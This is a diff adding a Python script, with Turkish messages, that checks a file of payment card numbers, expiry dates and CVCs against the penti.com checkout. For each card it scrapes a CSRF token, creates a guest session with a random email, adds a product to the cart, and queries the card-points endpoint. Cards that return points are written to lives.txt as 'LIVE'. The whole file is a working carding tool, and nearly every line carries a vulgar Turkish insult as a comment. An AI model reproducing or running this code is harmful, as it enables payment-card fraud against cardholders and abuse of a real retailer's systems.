@@ -1,0 +1,88 @@
+import requests as r
+import re
+import random
+import string
+import json
+#çalma ananı bacını sikerim @quiica
+#çalma ananı bacını sikerim @quiica
+G = "\033[92m"#çalma ananı bacını sikerim @quiica
+R = "\033[91m" #çalma ananı bacını sikerim @quiica
+B = "\033[94m" #çalma ananı bacını sikerim @quiica
+Y = "\033[93m" #çalma ananı bacını sikerim @quiica
+W = "\033[0m" #çalma ananı bacını sikerim @quiica
+#çalma ananı bacını sikerim @quiica
+def generate_random_email(length=10):
+    chars = string.ascii_lowercase + string.digits
+    return ''.join(random.choice(chars) for _ in range(length)) + "@gmail.com"
+#çalma ananı bacını sikerim @quiica
+#çalma ananı bacını sikerim @quiica
+file_path = input(f"{B}Combo dosya adını girin: {W}")
+#çalma ananı bacını sikerim @quiica
+try:
+    with open(file_path, "r", encoding="utf-8") as f:
+        lines = [line.strip() for line in f.readlines() if "|" in line]
+except FileNotFoundError:#çalma ananı bacını sikerim @quiica
+    print(f"{R}[!] Dosya bulunamadı!{W}")#çalma ananı bacını sikerim @quiica
+    exit()#çalma ananı bacını sikerim @quiica
+#çalma ananı bacını sikerim @quiica
+base_headers = {
+    'authority': 'www.penti.com',
+    'accept': 'application/json, text/javascript, */*; q=0.01',
+    'user-agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/119.0.0.0 Safari/537.36',
+    'x-requested-with': 'XMLHttpRequest'
+}#çalma ananı bacını sikerim @quiica
+#çalma ananı bacını sikerim @quiica
+for line in lines:#çalma ananı bacını sikerim @quiica
+    session = r.Session() #çalma ananı bacını sikerim @quiica
+    try:#çalma ananı bacını sikerim @quiica
+        parts = line.split('|')
+        cc, mm, yy, cvc = parts[0], parts[1].zfill(2), parts[2], parts[3]
+        if len(yy) == 2: yy = f"20{yy}"#çalma ananı bacını sikerim @quiica
+#çalma ananı bacını sikerim @quiica
+        res1 = session.get('https://www.penti.com/tr/checkout/multi/delivery-address/add', headers=base_headers, timeout=10)
+        csrf_find = re.search(r'name="CSRFToken" value="(.+?)"', res1.text)#çalma ananı bacını sikerim @quiica
+        #çalma ananı bacını sikerim @quiica
+        if not csrf_find:#çalma ananı bacını sikerim @quiica
+            print(f"{Y}[!] Proxy/IP Engeli veya Token Alınamadı. Geçiliyor...{W}")
+            continue
+        #çalma ananı bacını sikerim @quiica
+        csrf = csrf_find.group(1)
+
+      #çalma ananı bacını sikerim @quiica
+        session.post('https://www.penti.com/tr/login/checkout/guest', 
+                     data={'email': generate_random_email(), 'CSRFToken': csrf}, headers=base_headers)
+        #çalma ananı bacını sikerim @quiica
+        session.post('https://www.penti.com/tr/cart/add', 
+                     data={'qty': '1', 'productCodePost': 'PH7HC6N725SKWT8XL', 'CSRFToken': csrf}, headers=base_headers)
+#çalma ananı bacını sikerim @quiica
+
+        payload = {'cardNumber': cc, 'expireMonth': mm, 'expireYear': yy, 'cvc': cvc}
+        res_point = session.post(
+            'https://www.penti.com/tr/checkout/multi/delivery-address/cardPointInfo',#çalma ananı bacını sikerim @quiica
+            headers={**base_headers, 'content-type': 'application/json'},
+            json=payload,#çalma ananı bacını sikerim @quiica
+            timeout=15#çalma ananı bacını sikerim @quiica
+        )
+
+#çalma ananı bacını sikerim @quiica
+        if res_point.status_code == 200:#çalma ananı bacını sikerim @quiica
+            try:#çalma ananı bacını sikerim @quiica
+                res_json = res_point.json()
+#çalma ananı bacını sikerim @quiica
+                puan = res_json.get('pointAmount', {}).get('value', 0)
+                
+                if float(puan) > 0:
+                    print(f"{G}[LIVE] {cc}|{mm}|{yy}|{cvc} >> {puan}₺{W}")#çalma ananı bacını sikerim @quiica
+                    with open("lives.txt", "a") as f: f.write(f"{cc}|{mm}|{yy}|{cvc} >> {puan}₺\n")
+                else:
+                    print(f"{R}[DEAD] {cc}|{mm}|{yy}|{cvc} >> 0₺{W}")
+            except (json.JSONDecodeError, ValueError):
+                print(f"{Y}[?] Beklenmedik Yanıt Formatı: {cc}{W}")
+        else:#çalma ananı bacını sikerim @quiica
+            print(f"{R}[!] Site Hatası: {res_point.status_code} ({cc}){W}")
+
+    except Exception as e:
+        print(f"{R}[HATA] Bağlantı Kesildi veya İşlem Başarısız: {str(e)[:50]}{W}")
+
+
+
